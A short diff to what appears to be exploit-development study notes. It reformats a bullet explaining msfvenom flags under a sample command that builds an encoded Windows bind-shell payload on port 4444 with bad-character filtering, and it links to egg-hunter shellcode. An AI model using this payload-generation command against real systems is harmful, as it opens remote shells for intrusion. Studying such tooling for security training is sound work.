@@ -73,7 +73,7 @@ Sample msfvenom
 * `msfvenom -p windows/shell_bind_tcp -e x86/shikata_ga_nai -b ‘\x00\x0a’ -f perl EXITFUNC=seh LPORT=4444 `
 * -p –payload name
 * -e –encode format
-* ** -b –bad characters to omit(In this case “\x00” and “\x0a”) **
+* -b –bad characters to omit <======= (In this case “\x00” and “\x0a”)
 * -f –programming format
 
 * Can split code to smaller chunks https://code.google.com/archive/p/w32-seh-omelet-shellcode/
